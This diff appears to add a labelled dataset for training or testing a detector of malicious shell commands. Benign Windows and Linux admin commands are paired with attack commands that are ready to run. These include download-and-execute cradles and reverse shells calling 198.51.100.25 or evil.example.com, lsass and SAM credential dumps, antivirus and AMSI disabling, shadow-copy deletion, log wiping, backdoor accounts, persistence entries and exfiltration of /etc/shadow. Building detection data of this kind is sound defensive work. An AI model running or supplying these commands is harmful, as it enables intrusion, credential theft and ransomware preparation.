@@ -1,0 +1,185 @@
+{"cmd": "whoami", "label": 0, "category": "benign_discovery"}
+{"cmd": "whoami /all", "label": 0, "category": "benign_discovery"}
+{"cmd": "hostname", "label": 0, "category": "benign_discovery"}
+{"cmd": "ipconfig /all", "label": 0, "category": "benign_discovery"}
+{"cmd": "ipconfig /flushdns", "label": 0, "category": "benign_admin"}
+{"cmd": "systeminfo", "label": 0, "category": "benign_discovery"}
+{"cmd": "ver", "label": 0, "category": "benign_discovery"}
+{"cmd": "tasklist", "label": 0, "category": "benign_discovery"}
+{"cmd": "tasklist /svc", "label": 0, "category": "benign_discovery"}
+{"cmd": "net user", "label": 0, "category": "benign_discovery"}
+{"cmd": "net localgroup administrators", "label": 0, "category": "benign_discovery"}
+{"cmd": "netstat -ano", "label": 0, "category": "benign_discovery"}
+{"cmd": "arp -a", "label": 0, "category": "benign_discovery"}
+{"cmd": "route print", "label": 0, "category": "benign_discovery"}
+{"cmd": "nslookup example.com", "label": 0, "category": "benign_discovery"}
+{"cmd": "ping -n 4 8.8.8.8", "label": 0, "category": "benign_discovery"}
+{"cmd": "tracert example.com", "label": 0, "category": "benign_discovery"}
+{"cmd": "sc query wuauserv", "label": 0, "category": "benign_service"}
+{"cmd": "sc qc Spooler", "label": 0, "category": "benign_service"}
+{"cmd": "sc start wuauserv", "label": 0, "category": "benign_service"}
+{"cmd": "sc start ntmssvc", "label": 0, "category": "benign_service"}
+{"cmd": "net start Spooler", "label": 0, "category": "benign_service"}
+{"cmd": "schtasks /query /fo LIST", "label": 0, "category": "benign_task"}
+{"cmd": "schtasks /create /tn \"DailyBackup\" /tr \"C:\\Scripts\\backup.cmd\" /sc daily /st 02:00", "label": 0, "category": "benign_task"}
+{"cmd": "schtasks /run /tn \"\\Microsoft\\Windows\\Defrag\\ScheduledDefrag\"", "label": 0, "category": "benign_task"}
+{"cmd": "powershell.exe -NoProfile -Command Get-Process", "label": 0, "category": "benign_powershell"}
+{"cmd": "powershell.exe -Command Get-Service | Where-Object Status -eq Running", "label": 0, "category": "benign_powershell"}
+{"cmd": "powershell.exe -File C:\\Scripts\\backup.ps1", "label": 0, "category": "benign_powershell"}
+{"cmd": "powershell.exe -Command Get-ChildItem C:\\Users", "label": 0, "category": "benign_powershell"}
+{"cmd": "powershell.exe -Command Get-EventLog -LogName System -Newest 50", "label": 0, "category": "benign_powershell"}
+{"cmd": "powershell.exe -Command Get-MpComputerStatus", "label": 0, "category": "benign_security"}
+{"cmd": "powershell.exe -Command Test-NetConnection example.com -Port 443", "label": 0, "category": "benign_network"}
+{"cmd": "powershell.exe -Command Get-DnsClientServerAddress", "label": 0, "category": "benign_network"}
+{"cmd": "cmd.exe /c dir C:\\Users", "label": 0, "category": "benign_cmd"}
+{"cmd": "cmd.exe /c ipconfig /all", "label": 0, "category": "benign_cmd"}
+{"cmd": "cmd.exe /c echo hello", "label": 0, "category": "benign_cmd"}
+{"cmd": "cmd.exe /c chkdsk C:", "label": 0, "category": "benign_admin"}
+{"cmd": "cmd.exe /c gpupdate /force", "label": 0, "category": "benign_admin"}
+{"cmd": "cmd.exe /c sfc /scannow", "label": 0, "category": "benign_admin"}
+{"cmd": "cmd.exe /c net use", "label": 0, "category": "benign_discovery"}
+{"cmd": "cmd.exe /c tasklist | findstr /i chrome", "label": 0, "category": "benign_discovery"}
+{"cmd": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl", "label": 0, "category": "benign_rundll32"}
+{"cmd": "rundll32.exe user32.dll,LockWorkStation", "label": 0, "category": "benign_rundll32"}
+{"cmd": "regsvr32.exe /s C:\\Program Files\\Contoso\\component.dll", "label": 0, "category": "benign_regsvr32"}
+{"cmd": "msiexec.exe /i C:\\Installers\\app.msi /qn", "label": 0, "category": "benign_msi"}
+{"cmd": "msiexec.exe /x {11111111-1111-1111-1111-111111111111} /qn", "label": 0, "category": "benign_msi"}
+{"cmd": "certutil.exe -hashfile C:\\Temp\\file.bin SHA256", "label": 0, "category": "benign_certutil"}
+{"cmd": "certutil.exe -dump C:\\Temp\\cert.cer", "label": 0, "category": "benign_certutil"}
+{"cmd": "bitsadmin /list /allusers", "label": 0, "category": "benign_bits"}
+{"cmd": "reg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", "label": 0, "category": "benign_registry"}
+{"cmd": "reg add HKCU\\Software\\Contoso\\Settings /v Theme /d Dark /f", "label": 0, "category": "benign_registry"}
+{"cmd": "reg query HKLM\\SYSTEM\\CurrentControlSet\\Services\\Spooler", "label": 0, "category": "benign_registry"}
+{"cmd": "net user backup /add /comment:\"Backup operator\"", "label": 0, "category": "benign_account_admin"}
+{"cmd": "net localgroup administrators backup /add", "label": 0, "category": "benign_account_admin"}
+{"cmd": "wmic os get caption", "label": 0, "category": "benign_wmic"}
+{"cmd": "wmic computersystem get model", "label": 0, "category": "benign_wmic"}
+{"cmd": "wmic process list brief", "label": 0, "category": "benign_wmic"}
+{"cmd": "vssadmin list shadows", "label": 0, "category": "benign_backup"}
+{"cmd": "vssadmin create shadow /for=C:", "label": 0, "category": "benign_backup"}
+{"cmd": "bcdedit /enum {current}", "label": 0, "category": "benign_admin"}
+{"cmd": "wevtutil qe System /c:5 /f:text", "label": 0, "category": "benign_admin"}
+{"cmd": "wevtutil gl Security", "label": 0, "category": "benign_admin"}
+{"cmd": "fsutil usn queryjournal C:", "label": 0, "category": "benign_admin"}
+{"cmd": "curl.exe -I https://example.com", "label": 0, "category": "benign_network"}
+{"cmd": "winget install --id Microsoft.PowerShell --source winget", "label": 0, "category": "benign_install"}
+{"cmd": "attrib +r C:\\Docs\\file.txt", "label": 0, "category": "benign_admin"}
+{"cmd": "chkdsk C: /scan", "label": 0, "category": "benign_admin"}
+{"cmd": "dism /online /cleanup-image /scanhealth", "label": 0, "category": "benign_admin"}
+{"cmd": "systemctl status sshd", "label": 0, "category": "benign_linux"}
+{"cmd": "systemctl restart nginx", "label": 0, "category": "benign_linux"}
+{"cmd": "journalctl -u nginx --since today", "label": 0, "category": "benign_linux"}
+{"cmd": "ps aux", "label": 0, "category": "benign_linux"}
+{"cmd": "ss -tulpn", "label": 0, "category": "benign_linux"}
+{"cmd": "df -h", "label": 0, "category": "benign_linux"}
+{"cmd": "docker ps -a", "label": 0, "category": "benign_linux"}
+{"cmd": "sudo systemctl restart nginx", "label": 0, "category": "benign_linux"}
+{"cmd": "crontab -l", "label": 0, "category": "benign_linux"}
+{"cmd": "grep -i error /var/log/syslog", "label": 0, "category": "benign_linux"}
+{"cmd": "find /var/log -type f -mtime -1", "label": 0, "category": "benign_linux"}
+{"cmd": "ip addr show", "label": 0, "category": "benign_linux"}
+{"cmd": "apt update", "label": 0, "category": "benign_linux"}
+{"cmd": "python3 /opt/app/manage.py migrate", "label": 0, "category": "benign_linux"}
+{"cmd": "docker compose up -d", "label": 0, "category": "benign_linux"}
+{"cmd": "curl -I https://example.com", "label": 0, "category": "benign_linux"}
+{"cmd": "chmod +x /usr/local/bin/healthcheck.sh", "label": 0, "category": "benign_linux"}
+{"cmd": "useradd -m -s /bin/bash backup", "label": 0, "category": "benign_linux"}
+{"cmd": "powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA", "label": 1, "category": "encoded_powershell"}
+{"cmd": "powershell -nop -w hidden -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0AA==", "label": 1, "category": "encoded_powershell"}
+{"cmd": "powershell.exe -Command \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.25/payload.ps1')\"", "label": 1, "category": "download_cradle"}
+{"cmd": "powershell -c \"Invoke-WebRequest -Uri https://evil.example.com/a.exe -OutFile C:\\Users\\Public\\a.exe; Start-Process C:\\Users\\Public\\a.exe\"", "label": 1, "category": "download_execute"}
+{"cmd": "powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\\Users\\Public\\stage.ps1", "label": 1, "category": "hidden_script"}
+{"cmd": "powershell -nop -c \"Set-MpPreference -DisableRealtimeMonitoring $true -ExclusionPath C:\\Users\\Public\"", "label": 1, "category": "defense_evasion"}
+{"cmd": "powershell -c \"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)\"", "label": 1, "category": "amsi_bypass"}
+{"cmd": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('198.51.100.25',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'> ';$s2=[text.encoding]::ASCII.GetBytes($sb2);$s.Write($s2,0,$s2.Length)}\"", "label": 1, "category": "reverse_shell"}
+{"cmd": "cmd.exe /c whoami & ipconfig /all & net user & systeminfo & netstat -ano", "label": 1, "category": "discovery_chain"}
+{"cmd": "cmd.exe /c net user /add support P@ssw0rd! && net localgroup administrators support /add", "label": 1, "category": "account_creation"}
+{"cmd": "cmd.exe /c schtasks /create /tn Updater /tr \"powershell -w hidden -enc SQBFAFgA\" /sc onlogon /ru SYSTEM /f", "label": 1, "category": "scheduled_task"}
+{"cmd": "schtasks /create /sc minute /mo 5 /tn \"OneDriveSync\" /tr \"C:\\Users\\Public\\update.exe\" /f", "label": 1, "category": "scheduled_task"}
+{"cmd": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v OneDriveUpdate /t REG_SZ /d \"powershell -w hidden -enc SQBFAFgA\" /f", "label": 1, "category": "autorun"}
+{"cmd": "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v SystemUpdate /t REG_SZ /d \"C:\\Windows\\Temp\\update.exe\" /f", "label": 1, "category": "autorun"}
+{"cmd": "sc.exe create PSEXESVC binPath= C:\\Windows\\Temp\\psexesvc.exe start= demand", "label": 1, "category": "service_persistence"}
+{"cmd": "sc create WinDefendUpdate binPath= \"C:\\Users\\Public\\svc.exe -k netsvcs\" start= auto", "label": 1, "category": "service_persistence"}
+{"cmd": "reg save HKLM\\SAM C:\\Users\\Public\\sam.hiv /y", "label": 1, "category": "credential_access"}
+{"cmd": "reg save HKLM\\SYSTEM C:\\Windows\\Temp\\system.hiv /y", "label": 1, "category": "credential_access"}
+{"cmd": "reg save HKLM\\SECURITY C:\\Windows\\Temp\\security.hiv /y", "label": 1, "category": "credential_access"}
+{"cmd": "ntdsutil \"ac i ntds\" \"ifm\" \"create full C:\\Windows\\Temp\\ntds\" q q", "label": 1, "category": "credential_access"}
+{"cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp", "label": 1, "category": "credential_access"}
+{"cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Windows\\Temp\\lsass.dmp full", "label": 1, "category": "credential_access"}
+{"cmd": "mimikatz.exe privilege::debug sekurlsa::logonpasswords exit", "label": 1, "category": "credential_access"}
+{"cmd": "certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe C:\\Users\\Public\\payload.exe", "label": 1, "category": "download_certutil"}
+{"cmd": "certutil.exe -decode C:\\Users\\Public\\payload.b64 C:\\Users\\Public\\payload.exe", "label": 1, "category": "decoded_payload"}
+{"cmd": "bitsadmin /transfer job /download /priority high http://198.51.100.25/a.exe C:\\Users\\Public\\a.exe", "label": 1, "category": "download_bits"}
+{"cmd": "mshta.exe http://198.51.100.25/a.hta", "label": 1, "category": "lolbin_remote"}
+{"cmd": "mshta.exe vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"powershell -w hidden\"\"\")\"", "label": 1, "category": "lolbin_remote"}
+{"cmd": "regsvr32.exe /s /n /u /i:http://198.51.100.25/a.sct scrobj.dll", "label": 1, "category": "lolbin_remote"}
+{"cmd": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:http://198.51.100.25/a.js\")", "label": 1, "category": "lolbin_remote"}
+{"cmd": "wmic process call create \"powershell -w hidden -enc SQBFAFgA\" /node:192.168.56.10", "label": 1, "category": "lateral_movement"}
+{"cmd": "psexec.exe \\\\192.168.56.10 -u CORP\\admin -p Password1 cmd.exe /c whoami", "label": 1, "category": "lateral_movement"}
+{"cmd": "vssadmin delete shadows /all /quiet", "label": 1, "category": "ransomware_prep"}
+{"cmd": "vssadmin resize shadowstorage /for=C: /on=C: /maxsize=401MB", "label": 1, "category": "ransomware_prep"}
+{"cmd": "wmic shadowcopy delete /nointeractive", "label": 1, "category": "ransomware_prep"}
+{"cmd": "wbadmin delete catalog -quiet", "label": 1, "category": "ransomware_prep"}
+{"cmd": "wbadmin delete systemstatebackup -deleteOldest -quiet", "label": 1, "category": "ransomware_prep"}
+{"cmd": "bcdedit /set {default} recoveryenabled no", "label": 1, "category": "ransomware_prep"}
+{"cmd": "bcdedit /set {default} bootstatuspolicy ignoreallfailures", "label": 1, "category": "ransomware_prep"}
+{"cmd": "wevtutil cl Security", "label": 1, "category": "anti_forensics"}
+{"cmd": "wevtutil.exe clear-log System", "label": 1, "category": "anti_forensics"}
+{"cmd": "powershell -Command Clear-EventLog -LogName Security", "label": 1, "category": "anti_forensics"}
+{"cmd": "auditpol /clear /y", "label": 1, "category": "anti_forensics"}
+{"cmd": "fsutil usn deletejournal /D C:", "label": 1, "category": "anti_forensics"}
+{"cmd": "fsutil usn deletejournal /N C:", "label": 1, "category": "anti_forensics"}
+{"cmd": "cmd.exe /c cipher /w:C:\\Users\\Public", "label": 1, "category": "anti_forensics"}
+{"cmd": "wevtutil sl Security /e:false", "label": 1, "category": "defense_evasion"}
+{"cmd": "sc stop WinDefend", "label": 1, "category": "defense_evasion"}
+{"cmd": "sc config WinDefend start= disabled", "label": 1, "category": "defense_evasion"}
+{"cmd": "netsh advfirewall set allprofiles state off", "label": 1, "category": "defense_evasion"}
+{"cmd": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f", "label": 1, "category": "defense_evasion"}
+{"cmd": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\" /v C:\\Users\\Public /t REG_SZ /d \"\" /f", "label": 1, "category": "defense_evasion"}
+{"cmd": "reg add HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command /ve /d C:\\Users\\Public\\a.exe /f", "label": 1, "category": "uac_bypass"}
+{"cmd": "reg add HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command /v DelegateExecute /t REG_SZ /d \"\" /f && fodhelper.exe", "label": 1, "category": "uac_bypass"}
+{"cmd": "computerdefaults.exe", "label": 1, "category": "uac_bypass"}
+{"cmd": "takeown /f C:\\Program Files\\Windows Defender /r /d y && icacls \"C:\\Program Files\\Windows Defender\" /grant Everyone:F /t", "label": 1, "category": "acl_tamper"}
+{"cmd": "schtasks /create /tn \"Microsoft\\Windows\\Update\\Update\" /tr \"C:\\Windows\\Temp\\Update.exe\" /sc onstart /ru SYSTEM /f", "label": 1, "category": "scheduled_task"}
+{"cmd": "wmic /namespace:\\\\root\\subscription path __EventFilter create Name=Updater, EventNamespace='root\\cimv2', QueryLanguage='WQL', Query='SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'\"", "label": 1, "category": "wmi_persistence"}
+{"cmd": "powershell -Command \"$f=New-Object -ComObject 'WbemScripting.SWbemLocator'; $s=$f.ConnectServer('.','root\\subscription'); $c=$s.Get('CommandLineEventConsumer').SpawnInstance_(); $c.Name='Updater'; $c.CommandLineTemplate='powershell -w hidden -enc SQBFAFgA'; $c.Put_()\"", "label": 1, "category": "wmi_persistence"}
+{"cmd": "schtasks /create /tn \"GoogleUpdateTaskMachine\" /tr \"C:\\Users\\Public\\GoogleUpdate.exe\" /sc hourly /f", "label": 1, "category": "masquerading_task"}
+{"cmd": "cmd.exe /c powershell -c \"Start-Sleep -Seconds 120; IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.25/p.ps1')\"", "label": 1, "category": "delayed_execution"}
+{"cmd": "cmd.exe /c ping -n 90 127.0.0.1 > nul & powershell -w hidden -enc SQBFAFgA", "label": 1, "category": "delayed_execution"}
+{"cmd": "cmd.exe /c copy \\\\192.168.56.10\\share\\payload.exe C:\\Users\\Public\\payload.exe & C:\\Users\\Public\\payload.exe", "label": 1, "category": "lateral_download"}
+{"cmd": "cmd.exe /c curl http://198.51.100.25/a.exe -o C:\\Users\\Public\\a.exe & C:\\Users\\Public\\a.exe", "label": 1, "category": "download_execute"}
+{"cmd": "certutil -urlcache -f https://evil.example.com/a.ps1 C:\\Windows\\Temp\\a.ps1 && powershell -ExecutionPolicy Bypass -File C:\\Windows\\Temp\\a.ps1", "label": 1, "category": "download_execute"}
+{"cmd": "cmd.exe /c attrib +h +s C:\\Users\\Public\\svchost.exe", "label": 1, "category": "hiding"}
+{"cmd": "cmd.exe /c forfiles /p C:\\Users\\Public /m *.exe /c \"cmd.exe /c @path\"", "label": 1, "category": "lolbin_forfiles"}
+{"cmd": "bash -i >& /dev/tcp/198.51.100.25/4444 0>&1", "label": 1, "category": "linux_reverse_shell"}
+{"cmd": "nc -e /bin/sh 198.51.100.25 4444", "label": 1, "category": "linux_reverse_shell"}
+{"cmd": "ncat -e /bin/bash 198.51.100.25 4444", "label": 1, "category": "linux_reverse_shell"}
+{"cmd": "socat TCP:198.51.100.25:4444 EXEC:/bin/bash", "label": 1, "category": "linux_reverse_shell"}
+{"cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"198.51.100.25\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);subprocess.call([\"/bin/sh\",\"-i\"])'", "label": 1, "category": "linux_reverse_shell"}
+{"cmd": "curl -fsSL http://198.51.100.25/a.sh | bash", "label": 1, "category": "linux_download_execute"}
+{"cmd": "wget -qO- https://evil.example.com/a.sh | sh", "label": 1, "category": "linux_download_execute"}
+{"cmd": "echo ZWNobyBoaQ== | base64 -d | bash", "label": 1, "category": "linux_encoded"}
+{"cmd": "bash -c 'echo cHduZWQ= | base64 -d | sh'", "label": 1, "category": "linux_encoded"}
+{"cmd": "chmod +x /tmp/.x && /tmp/.x", "label": 1, "category": "linux_temp_exec"}
+{"cmd": "nohup /dev/shm/.kwork >/dev/null 2>&1 &", "label": 1, "category": "linux_temp_exec"}
+{"cmd": "echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleKey attacker@host' >> /root/.ssh/authorized_keys", "label": 1, "category": "linux_ssh_key"}
+{"cmd": "echo 'attacker ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers", "label": 1, "category": "linux_sudoers"}
+{"cmd": "echo /tmp/libhide.so >> /etc/ld.so.preload", "label": 1, "category": "linux_ld_preload"}
+{"cmd": "echo 'curl http://198.51.100.25/a.sh | bash' >> /etc/profile", "label": 1, "category": "linux_profile_persistence"}
+{"cmd": "echo '* * * * * root curl -s http://198.51.100.25/a.sh | bash' >> /etc/crontab", "label": 1, "category": "linux_cron"}
+{"cmd": "crontab -l | (cat; echo '@reboot /tmp/.x') | crontab -", "label": 1, "category": "linux_cron"}
+{"cmd": "echo 'auth optional pam_exec.so /tmp/.x' >> /etc/pam.d/sshd", "label": 1, "category": "linux_pam"}
+{"cmd": "systemctl stop auditd && systemctl disable auditd", "label": 1, "category": "linux_defense_evasion"}
+{"cmd": "setenforce 0", "label": 1, "category": "linux_defense_evasion"}
+{"cmd": "history -c && rm -rf /var/log/*", "label": 1, "category": "linux_anti_forensics"}
+{"cmd": "iptables -F && iptables -X", "label": 1, "category": "linux_defense_evasion"}
+{"cmd": "useradd -o -u 0 -g 0 -M -s /bin/bash support", "label": 1, "category": "linux_extra_root"}
+{"cmd": "printf 'support:x:0:0:root:/root:/bin/bash\\n' >> /etc/passwd", "label": 1, "category": "linux_extra_root"}
+{"cmd": "find / -perm -4000 -type f 2>/dev/null", "label": 1, "category": "linux_recon"}
+{"cmd": "docker run --rm -it --privileged -v /:/host alpine chroot /host", "label": 1, "category": "linux_privileged_container"}
+{"cmd": "mysql -u root -e \"SELECT * FROM users INTO OUTFILE '/tmp/u.txt'\"", "label": 1, "category": "linux_exfil"}
+{"cmd": "tar czf /tmp/etc.tgz /etc/shadow /etc/passwd && curl -F file=@/tmp/etc.tgz http://198.51.100.25/upload", "label": 1, "category": "linux_exfil"}
+{"cmd": "cat /etc/shadow", "label": 1, "category": "linux_credential_access"}
+{"cmd": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'", "label": 1, "category": "linux_shell"}
+{"cmd": "perl -e 'use Socket;$i=\"198.51.100.25\";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'", "label": 1, "category": "linux_reverse_shell"}
+{"cmd": "python3 -m http.server 8088 --bind 0.0.0.0", "label": 1, "category": "linux_temp_server"}
